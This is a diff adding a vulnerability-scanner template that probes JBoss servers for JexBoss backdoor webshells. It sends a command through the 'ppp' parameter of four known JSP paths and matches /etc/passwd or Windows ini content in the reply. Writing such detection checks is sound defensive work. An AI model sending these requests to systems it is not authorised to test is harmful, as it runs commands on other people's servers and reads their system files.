@@ -1,0 +1,32 @@
+id: jexboss-backdoor
+info:
+  name: JexBoss - Remote Code Execution
+  severity: critical
+  tags:
+  - backdoor
+  - jboss
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jexws/jexws.jsp?ppp={{url_encode(''{{command}}'')}}'
+  - '{{BaseURL}}/jexws4/jexws4.jsp?ppp={{url_encode(''{{command}}'')}}'
+  - '{{BaseURL}}/jexinv4/jexinv4.jsp?ppp={{url_encode(''{{command}}'')}}'
+  - '{{BaseURL}}/jbossass/jbossass.jsp?ppp={{url_encode(''{{command}}'')}}'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+    - \[(font|extension|file)s\]
+  - type: word
+    part: header
+    condition: or
+    words:
+    - 'X-Powered-By: Servlet'
+fingerprint:
+  technologies:
+  - jboss
